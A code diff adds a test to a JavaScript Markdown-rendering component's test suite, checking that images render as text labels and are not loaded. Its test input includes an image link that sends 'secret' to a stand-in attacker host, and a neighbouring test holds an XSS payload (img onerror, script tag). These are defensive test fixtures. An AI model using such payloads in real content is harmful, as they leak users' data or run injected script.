@@ -17,6 +17,11 @@ describe('Markdown', () => {
     const targets = [...container.querySelectorAll('a')].map((a) => [a.textContent, a.getAttribute('target')]);
     expect(targets).toEqual([['a', null], ['b', '_blank'], ['c', '_blank']]);
   });
+  it('names an image and never loads it', () => {
+    const { container } = render(<Markdown text={'![a chart](https://evil.example/?d=secret) and ![][1]\n\n[1]: https://evil.example/x.png'} />);
+    expect(container.querySelector('img')).toBeNull();
+    expect(container.textContent).toContain('[image: a chart]');
+  });
   it('never renders raw HTML from the text', () => {
     const { container } = render(<Markdown text={'hi <img src=x onerror="alert(1)"> <script>bad()</script>'} />);
     expect(container.querySelector('img')).toBeNull();
